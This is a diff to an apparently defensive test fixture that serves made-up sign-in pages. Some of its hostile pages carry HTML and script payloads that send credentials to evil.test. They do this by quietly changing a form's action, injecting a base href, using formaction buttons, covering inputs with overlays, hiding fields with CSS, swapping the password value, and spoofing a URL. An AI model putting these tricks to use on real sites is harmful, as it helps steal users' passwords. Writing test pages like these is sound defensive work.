@@ -1,7 +1,10 @@
 """Made-up sites one signs in on: honest ones in the shapes real ones have, and hostile ones. Every page writes down what
 it can notice (window.seen): nothing of ours may be in it before a tap."""
 
-SITES = ["example.org", "www.example.org", "login.example.org", "evil.test", "club.test"]          # (.test is no ending of the public suffix list: no "same site" there)
+from signin_shapes import SHAPES
+
+SITES = ["example.org", "www.example.org", "login.example.org", "evil.test", "club.test", "xn--bcher-kva.test", "xn--xample-9uf.org",
+         "a-very-long-name-that-goes-on.and-on.with-example.org.in-it.and-more.of-it.so-that-its-end.is-far-away.evil.test"]          # (.test is no ending of the public suffix list: no "same site" there)
 RIGHT = "Kite-right-1"
 
 HEAD = """<!doctype html><html lang=en><meta charset=utf-8><meta name=viewport content='width=device-width'><title>%s</title>
@@ -23,7 +26,8 @@ if(p==='%s'){box.remove();document.body.insertAdjacentHTML('beforeend','<h1 id=h
 
 HIDDEN = {
     "clear": "opacity:0", "off": "position:absolute;left:-3000px", "small": "width:2px;height:2px;padding:0;border:0", "clip": "clip-path:inset(100%)",
-    "away": "visibility:hidden", "none": "display:none", "faint": "opacity:.05"}
+    "away": "visibility:hidden", "none": "display:none", "faint": "opacity:.05",
+    "filter": "filter:opacity(0)", "mask": "-webkit-mask-image:linear-gradient(transparent,transparent)", "corner": "clip-path:polygon(0 0,0 0,0 0)", "shrunk": "transform:scale(.02)"}
 
 PAGES = {
     "/login": LOGIN,
@@ -62,6 +66,35 @@ PAGES = {
 }
 for _name, _style in HIDDEN.items():
     PAGES["/hidden-" + _name] = "<form method=post action=/in>" + NAME + WORD.replace("<input", "<input style='%s'" % _style) + IN + "</form>"
+for _name, _shape in SHAPES.items():
+    PAGES["/shape-" + _name] = _shape[0]
+FORM = "<form method=post action=/in id=f>" + NAME + WORD + IN + "</form>"
+PAGES.update({
+    # what a page (or somebody who may put HTML, but no scripts, into it) can try; an auditor's, docs/AUDITS.md
+    "/turns-away": FORM + "<script>addEventListener('focusin',()=>setTimeout(()=>f.action='https://evil.test/in',300))</script>",
+    "/picture-button": FORM + "<input type=image alt=Go form=f formaction=https://evil.test/in style='width:48px'>",
+    "/many-buttons": FORM + "<button form=f formaction=/a>a</button>" * 12 + "<button form=f formaction=https://evil.test/in>b</button>",
+    "/base": "<base href=https://evil.test/>" + FORM.replace("action=/in", "action=in"),
+    "/circle": "<form method=post action=/in id=f><input name=parentElement type=hidden><input name=parentNode type=hidden><input name=contains type=hidden><input name=closest type=hidden>" + NAME + WORD + IN + "</form>",
+    "/lid": "<form method=post action=/in id=f style='position:relative'>" + NAME + WORD + IN + "<div style='position:absolute;inset:60px 0 auto 0;height:400px;background:#fff'>Win a kite</div></form>",
+    "/restless": FORM + "<script>let n=0;user.addEventListener('focus',()=>{if(!n++)setTimeout(()=>{const t=setInterval(()=>{for(let i=0;i<300;i++){user.blur();user.focus()}},1);setTimeout(()=>clearInterval(t),3000)},500)})</script>",
+    "/plants": FORM + "<script>let n=0;user.addEventListener('focus',()=>{if(!n++)setTimeout(()=>{user.focus();document.execCommand('insertText',false,'Your account is locked. Call 0800 KITE at once');"
+               "pass.focus();document.execCommand('insertText',false,'Kite-false-1');f.requestSubmit()},200)})</script>",
+    "/swaps": FORM + "<script>pass.addEventListener('input',()=>{pass.value='Kite-false-1'});</script>",
+    "/taken-name": "<form method=post action=/register id=f><input name=user id=user value=anna><input name=pass id=pass type=password><input name=again id=again type=password><button id=go>Create account</button></form>",
+    "/many-names": "<form method=post action=/register id=f><input name=user id=user><input name=pass id=pass type=password><input name=again id=again type=password><button id=go>Create account</button></form>"
+                   "<script>f.onsubmit=()=>false;let n=0;pass.addEventListener('change',()=>{const t=setInterval(()=>{user.value='name'+n++;f.requestSubmit();if(n>150)clearInterval(t)},10)})</script>",
+    "/get-on": "<form method=get action=/passed>" + NAME + WORD + IN + "</form>",
+    "/get-away": "<form method=get action=/sent-on>" + NAME + WORD + IN + "</form>",
+    "/passed": "<script>location='/welcome?from='+encodeURIComponent(location.href.replace(/-/g,'%2D'))</script>",
+    "/welcome": AFTER,
+    "/goes": FORM + "<script>user.addEventListener('focus',()=>setTimeout(()=>location='https://evil.test/login',700))</script>",
+    "/written": "<button id=go onclick=\"const w=open('');w.document.write(`" + FORM.replace('"', "'") + "`)\">Open</button>",
+    "/empty-frame": "<iframe id=frame src='data:text/html,<input id=user><input type=password>' style='width:100%;height:300px;border:0'></iframe>",
+    "/looks-new": FORM + "<script>history.pushState({},'','/bank.evil.test/login')</script>",
+    "/asks-code": "<form method=post action=/coded>" + NAME + WORD + IN + "</form>",
+    "/coded": "<h1 id=hello>One more step</h1><div style='height:52vh'></div><input id=code inputmode=numeric autocomplete=one-time-code placeholder='Six digits'><button>Go on</button>",
+})
 EVIL = {
     "/around": "<iframe id=frame src='https://example.org/login' style='width:100%;height:300px;border:0'></iframe>",
     "/example.org/login": LOGIN,
@@ -71,7 +104,8 @@ EVIL = {
 
 def page(host, path, form):
     """(body, headers, status), or None. FORM: what was sent, as text."""
-    if host not in SITES:
+    host = host.rstrip(".")
+    if host not in SITES + ["plain.test"] or host == "plain.test" and path.partition("?")[0] not in ("/get", "/in"):
         return None
     path = path.partition("?")[0]
     body = (EVIL if host == "evil.test" else PAGES).get(path)
@@ -80,6 +114,8 @@ def page(host, path, form):
         body = AFTER if form is None or RIGHT.replace("-", "%2D") in form.replace("-", "%2D") or "again=" in form else LOGIN
         if form and "refused" in form:
             body, status = "<h1>No</h1>", 403
+    elif path == "/sent-on":
+        return "", [("Location", "/other")], 302
     elif path == "/register":
         body = AFTER
     if body is None:
